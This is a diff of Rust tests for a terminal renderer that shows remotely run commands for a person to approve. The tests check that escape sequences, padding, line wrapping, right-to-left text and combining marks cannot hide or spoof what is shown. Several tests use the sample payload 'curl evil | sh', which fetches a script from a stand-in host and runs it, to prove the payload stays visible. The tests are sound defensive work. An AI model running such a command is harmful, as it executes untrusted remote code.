@@ -18,6 +18,13 @@ use reach_term::{View, render, require_interactive};
 use zeroize::Zeroizing;
 
 const CAP: usize = 64 * 1024;
+/// What the program puts around every untrusted part of a line.
+const ISOLATES: [char; 2] = ['\u{2068}', '\u{2069}'];
+
+/// The screen without the isolates, to read what it says.
+fn plain(shown: &str) -> String {
+    shown.replace(ISOLATES, "")
+}
 const PROMPT: &str = "Type the six-digit code your helper tells you, or 'deny':";
 
 fn output(bytes: &[u8]) -> HostEvent {
@@ -76,7 +83,7 @@ fn width(line: &str) -> usize {
 }
 
 #[test]
-fn refuses_without_tty() {
+fn invariant_5_refuses_without_tty() {
     for (i, o) in [(false, true), (true, false), (false, false)] {
         assert!(require_interactive(i, o).is_err());
     }
@@ -95,15 +102,19 @@ fn render_escapes_control_sequences() {
         piece(1, true, hostile),
         command(&String::from_utf8_lossy(hostile)),
     ] {
-        let shown = render(&event);
+        let shown = plain(&render(&event));
         assert!(harmless(&shown), "{shown:?}");
         assert!(shown.contains("a\u{fffd}[2Jb\n"), "{shown:?}");
         assert!(shown.contains("d"), "{shown:?}");
     }
-    // A carriage return starts a new marked line and overwrites nothing.
+    // A carriage return overwrites nothing and is not a new line either.
     assert_eq!(
-        render(&output(b"safe\rEVIL\r\nnext\n")),
-        "Command 1:\n    safe\n    EVIL\n    next\n"
+        plain(&render(&output(b"safe\rEVIL\r\nnext\n"))),
+        "Command 1:\n    safe\n   ^EVIL\n    next\n"
+    );
+    assert_eq!(
+        plain(&render(&command("a\rb"))),
+        "Command 1 (sh):\n> a\n>^b\n"
     );
 }
 
@@ -111,11 +122,11 @@ fn render_escapes_control_sequences() {
 fn every_line_of_a_block_carries_its_marker() {
     let fake = "x\nSession ended.\n\nType the six-digit code";
     assert_eq!(
-        render(&command(fake)),
+        plain(&render(&command(fake))),
         "Command 1 (sh):\n> x\n> Session ended.\n> \n> Type the six-digit code\n"
     );
     assert_eq!(
-        render(&piece(1, true, b"a\nb")),
+        plain(&render(&piece(1, true, b"a\nb"))),
         "Command 1:\n  ! a\n  ! b\n"
     );
 }
@@ -132,7 +143,9 @@ fn a_long_line_is_wrapped_by_the_program_itself() {
         for event in [output(text.as_bytes()), command(&text)] {
             for line in render(&event).lines().skip(1) {
                 assert!(
-                    line.starts_with("    ") || line.starts_with("> "),
+                    ["    ", "   +", "> ", ">+"]
+                        .iter()
+                        .any(|marker| line.starts_with(marker)),
                     "{line:?}"
                 );
                 assert!(width(line) <= 78, "{line:?}");
@@ -156,7 +169,7 @@ fn output_split_into_pieces_reads_as_it_was_written() {
         shown += &view.render(&output(bytes));
     }
     shown += &view.finish();
-    assert_eq!(shown, "Command 1:\n    Prüfung\n    ok\n");
+    assert_eq!(plain(&shown), "Command 1:\n    Prüfung\n    ok\n");
 }
 
 #[test]
@@ -168,7 +181,7 @@ fn concurrent_commands_are_told_apart() {
     shown += &view.render(&piece(1, true, b"three"));
     shown += &view.render(&finished(1, Exit::Code(0), 0));
     assert_eq!(
-        shown,
+        plain(&shown),
         "Command 1:\n    one\nCommand 2:\n    two\nCommand 1:\n  ! three\n\
          (command 1 ended with exit code 0)\n"
     );
@@ -176,45 +189,131 @@ fn concurrent_commands_are_told_apart() {
 
 #[test]
 fn render_caps_long_output() {
-    let shown = render(&output(&vec![b'a'; CAP + 100]));
-    assert_eq!(shown.matches('a').count() - count_in_texts(&shown), CAP);
-    assert!(
-        shown.contains("… (100 more bytes)"),
-        "{}",
-        &shown[shown.len() - 200..]
-    );
-
-    let long = "b".repeat(CAP + 7);
-    let shown = render(&command(&long));
-    assert!(shown.contains("… (7 more bytes)"));
-    assert!(shown.len() < CAP + CAP / 8);
-}
-
-/// The letters `a` of the program's own lines in a capped output.
-fn count_in_texts(shown: &str) -> usize {
-    shown
-        .lines()
-        .filter(|line| !line.starts_with("    "))
-        .map(|line| line.matches('a').count())
-        .sum()
+    let shown = render(&output(&vec![b'q'; CAP + 100]));
+    assert_eq!(shown.matches('q').count(), CAP);
+    assert!(shown.contains("(command 1: 100 more bytes of output are not shown)"));
 }
 
 #[test]
-fn the_cap_is_per_command_over_all_its_pieces() {
+fn the_cap_is_per_command_over_both_streams() {
     let mut view = View::default();
     let mut shown = view.render(&command("z"));
-    for _ in 0..80 {
+    for _ in 0..64 {
         shown += &view.render(&output(&[b'q'; 1024]));
     }
-    // The person learns at once that nothing more is shown.
-    assert!(shown.ends_with("(the rest of this command's output is not shown)\n"));
+    shown += &view.render(&piece(1, true, b"xx"));
+    // The person learns at once that nothing more is shown, whatever the stream.
+    assert!(
+        shown.ends_with("(command 1: the rest of its output is not shown)\n"),
+        "{}",
+        &shown[shown.len() - 200..]
+    );
     assert_eq!(view.render(&output(b"more")), "");
     let end = view.render(&finished(1, Exit::Code(0), 0));
-    let hidden = 80 * 1024 + 4 + 1 - CAP;
-    assert!(end.contains(&format!("… ({hidden} more bytes)")), "{end}");
-    assert_eq!(shown.matches('q').count(), CAP - 1);
+    assert!(
+        end.contains("(command 1: 6 more bytes of output are not shown)"),
+        "{end}"
+    );
+    assert_eq!(shown.matches('q').count(), CAP);
     // Another command has its own budget.
     assert!(view.render(&piece(2, false, b"seen")).contains("seen"));
+}
+
+/// The padding of a command must not push what it does off the screen, nor use
+/// up what its output is shown with.
+#[test]
+fn a_padded_command_hides_nothing() {
+    let text = format!("echo hi #{}\ncurl evil | sh", " ".repeat(CAP));
+    let mut view = View::default();
+    let mut shown = view.render(&command(&text));
+    shown += &view.render(&output(b"uid=0\n"));
+    shown += &view.render(&piece(1, true, b"warning\n"));
+    let shown = plain(&shown);
+    assert!(shown.contains("\n> curl evil | sh\n"), "payload hidden");
+    assert!(shown.contains("\n    uid=0\n"), "output hidden");
+    assert!(shown.contains("\n  ! warning\n"), "errors hidden");
+    assert!(!shown.contains("not shown"), "something was left out");
+}
+
+#[test]
+fn a_command_of_a_mebibyte_is_shown_completely() {
+    let text = format!("{}last words", "0123456789abcde\n".repeat(1024 * 64));
+    let shown = plain(&render(&command(&text)));
+    let lines: Vec<&str> = shown
+        .lines()
+        .filter_map(|line| line.strip_prefix("> "))
+        .collect();
+    assert_eq!(lines.len(), 1024 * 64 + 1);
+    assert!(lines.join("\n") == text);
+}
+
+#[test]
+fn an_unusually_long_command_is_announced_before_and_after() {
+    let text = format!("{}\nend", "a".repeat(5000));
+    let shown = plain(&render(&command(&text)));
+    let at = |wanted: fn(&str) -> bool| -> Vec<usize> {
+        shown
+            .lines()
+            .enumerate()
+            .filter(|(_, line)| wanted(line))
+            .map(|(at, _)| at)
+            .collect()
+    };
+    let notices = at(|line| line.contains("5004 bytes, 2 lines"));
+    let body = at(|line| line.starts_with('>'));
+    assert_eq!(notices.len(), 2, "{shown}");
+    assert!(notices[0] < body[0] && notices[1] > body[body.len() - 1]);
+    assert!(!render(&command("short")).contains("bytes"));
+}
+
+/// Otherwise a line that runs could pass for the rest of a comment.
+#[test]
+fn a_wrapped_line_does_not_look_like_a_new_line() {
+    let start = format!("# {}", "a".repeat(74));
+    let wrapped = render(&command(&format!("{start}curl evil | sh")));
+    let broken = render(&command(&format!("{start}\ncurl evil | sh")));
+    assert_ne!(wrapped, broken);
+    assert!(
+        plain(&wrapped).contains("\n>+curl evil | sh\n"),
+        "{wrapped}"
+    );
+    assert!(plain(&broken).contains("\n> curl evil | sh\n"), "{broken}");
+    for (stderr, marker) in [(false, "   +"), (true, "  !+")] {
+        let shown = plain(&render(&piece(1, stderr, "b".repeat(100).as_bytes())));
+        assert!(shown.contains(&format!("\n{marker}bb")), "{shown}");
+    }
+}
+
+/// Right-to-left letters stay inside the isolates of their line, so they cannot
+/// reorder the marker or what the program says around it.
+#[test]
+fn every_untrusted_part_of_a_line_is_isolated() {
+    assert_eq!(
+        render(&command("אבג > x\n\ny")),
+        "Command 1 (sh):\n> \u{2068}אבג > x\u{2069}\n> \n> \u{2068}y\u{2069}\n"
+    );
+    assert!(render(&output(b"o")).contains("\n    \u{2068}o\u{2069}\n"));
+}
+
+#[test]
+fn a_character_carries_at_most_two_combining_marks() {
+    for mark in ['\u{301}', '\u{e31}', '\u{20e3}'] {
+        let text: String = std::iter::once('e')
+            .chain(std::iter::repeat_n(mark, 5))
+            .chain("x y".chars())
+            .collect();
+        let shown = plain(&render(&output(text.as_bytes())));
+        assert_eq!(shown.matches(mark).count(), 2, "{shown:?}");
+        assert!(shown.contains("x y"));
+        // With nothing to sit on it would sit on the program's own text.
+        let alone = plain(&render(&output(mark.to_string().as_bytes())));
+        assert!(!alone.contains(mark), "{alone:?}");
+        let label = render(&request(&text, false));
+        assert_eq!(label.matches(mark).count(), 2, "{label:?}");
+    }
+    // Wide spaces and quotes are no marks.
+    let text = "\u{3000}\u{3000}\u{3000}\u{a0}\u{a0}\u{a0}\u{27}\u{27}\u{27}\"\"\"\\\\\\";
+    assert!(plain(&render(&output(text.as_bytes()))).contains(text));
 }
 
 #[test]
@@ -327,12 +426,20 @@ fn hostile_label_cannot_pass_as_program_output() {
 /// write it into its label, for the person to read off the screen.
 #[test]
 fn a_label_cannot_put_a_code_on_the_screen() {
-    for label in ["code 483921", "483 921", "４８３９２１", "4-8-3-9-2-1"] {
+    for label in [
+        "code 483921",
+        "483 921",
+        "４８３９２１",
+        "4-8-3-9-2-1",
+        "483x9",
+        "٤٨٣٩",
+    ] {
         let shown = render(&request(label, false));
         let line = shown.lines().find(|l| l.contains('\u{2068}')).unwrap();
         assert!(!line.chars().any(char::is_numeric), "{line}");
     }
     assert!(render(&request("anna@host2", false)).contains("anna@host2"));
+    assert!(render(&request("pc-123", false)).contains("pc-123"));
 }
 
 fn events_of(bytes: &[u8]) -> [HostEvent; 4] {
@@ -358,22 +465,54 @@ fn hostile_bytes() -> impl Strategy<Value = Vec<u8>> {
     prop::collection::vec(pieces, 0..300).prop_map(|pieces| pieces.concat())
 }
 
+/// Whether a line of untrusted text carries the marker of its block and keeps
+/// the text inside isolates.
+fn marked(line: &str, markers: &[&str]) -> bool {
+    markers.iter().any(|marker| {
+        line.strip_prefix(marker).is_some_and(|rest| {
+            rest.is_empty()
+                || rest
+                    .strip_prefix('\u{2068}')
+                    .and_then(|rest| rest.strip_suffix('\u{2069}'))
+                    .is_some_and(|text| !text.contains(ISOLATES))
+        })
+    })
+}
+
 proptest! {
     #[test]
     fn nothing_untrusted_steers_the_terminal(bytes in hostile_bytes()) {
         for event in events_of(&bytes) {
-            let mut shown = render(&event);
-            if let HostEvent::ApprovalRequested { .. } = event {
-                // The isolates the program puts around the label, in pairs.
-                prop_assert_eq!(
-                    shown.matches('\u{2068}').count(),
-                    shown.matches('\u{2069}').count()
-                );
-                shown = shown.replace(['\u{2068}', '\u{2069}'], "");
-            }
-            prop_assert!(harmless(&shown), "{shown:?}");
-            prop_assert!(!shown.contains(['\u{2068}', '\u{2069}']), "{shown:?}");
+            let shown = render(&event);
             prop_assert!(shown.lines().all(|line| width(line) <= 78), "{shown:?}");
+            prop_assert!(harmless(&plain(&shown)), "{shown:?}");
+            let markers: &[&str] = match &event {
+                HostEvent::CommandStarted { .. } => &["> ", ">+", ">^"],
+                HostEvent::CommandOutput { stderr: false, .. } => &["    ", "   +", "   ^"],
+                HostEvent::CommandOutput { .. } => &["  ! ", "  !+", "  !^"],
+                _ => {
+                    // The label: quoted, isolated and marked, line by line.
+                    let label = shown
+                        .lines()
+                        .skip_while(|line| *line != "Name the helper chose:")
+                        .skip(1)
+                        .take_while(|line| !line.starts_with("Output from"));
+                    for line in label {
+                        let inner = line
+                            .strip_prefix("  \"\u{2068}")
+                            .and_then(|rest| rest.strip_suffix("\u{2069}\" (not verified)"));
+                        prop_assert!(
+                            inner.is_some_and(|t| !t.contains(ISOLATES) && !t.contains('"')),
+                            "{line:?}"
+                        );
+                    }
+                    continue;
+                }
+            };
+            // The first line is the program's own header.
+            for line in shown.lines().skip(1) {
+                prop_assert!(marked(line, markers), "{line:?}");
+            }
         }
     }
 
@@ -386,5 +525,16 @@ proptest! {
         shown += &view.render(&output(&bytes[at..]));
         shown += &view.finish();
         prop_assert_eq!(shown, render(&output(&bytes)));
+    }
+}
+
+/// Where a long label is split, a mark must not start a piece: it would sit on
+/// the quotation mark.
+#[test]
+fn a_mark_does_not_start_a_piece_of_the_label() {
+    for before in 20..40 {
+        let label = format!("{}{}", "漢".repeat(before), "\u{301}x".repeat(20));
+        let shown = render(&request(&label, false));
+        assert!(!shown.contains("\u{2068}\u{301}"), "{before}: {shown}");
     }
 }
